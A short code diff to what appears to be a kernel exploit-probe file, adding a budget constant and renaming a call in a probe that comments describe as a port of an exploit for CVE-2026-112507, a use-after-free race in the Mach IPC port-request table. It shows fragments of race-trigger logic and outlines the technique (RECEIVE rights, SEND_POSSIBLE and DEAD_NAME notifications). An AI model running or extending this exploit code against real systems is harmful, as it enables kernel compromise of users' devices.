@@ -7309,6 +7309,8 @@ static void aio_krw_probe(void) {
     sum_line("aiokrw: done");
 }
 
+#define IPCREQ_TOTAL_BUDGET 6000
+
 // ===== ipcreq_probe: CVE-2026-112507 ipc port-request table UAF race =====
 // Port of cinder27 CVE-2026-112507.c - refined request-table index race:
 // allocate RECEIVE rights, arm SEND_POSSIBLE+DEAD_NAME notifications with
@@ -7473,7 +7475,7 @@ static void *ipcreq_worker(void *arg) {
 
         int slice = g_ipcreq_depth < remaining ? g_ipcreq_depth : remaining;
         long refused = 0;
-        ipcreq_result res = ring(mach_task_self(), slice, &slice, &refused);
+        ipcreq_result res = ipcreq_ring(mach_task_self(), slice, &slice, &refused);
         if (refused > 0) {
             pthread_mutex_lock(&g_ipcS.lock);
             g_ipcS.notifications_refused += refused;
@@ -7527,7 +7529,7 @@ static void ipcreq_probe(void)
     printf("[ipcreq] CVE-2026-112507 request-table race start\n");
     sum_line("ipcreq: ipc request-table race start");
     pthread_mutex_init(&g_ipcS.lock, NULL);
-    g_ipcS.budget = TOTAL_BUDGET;
+    g_ipcS.budget = IPCREQ_TOTAL_BUDGET;
     struct timespec start;
     clock_gettime(CLOCK_MONOTONIC, &start);
     g_ipcreq_deadline.tv_sec = (time_t)(start.tv_sec + 8);
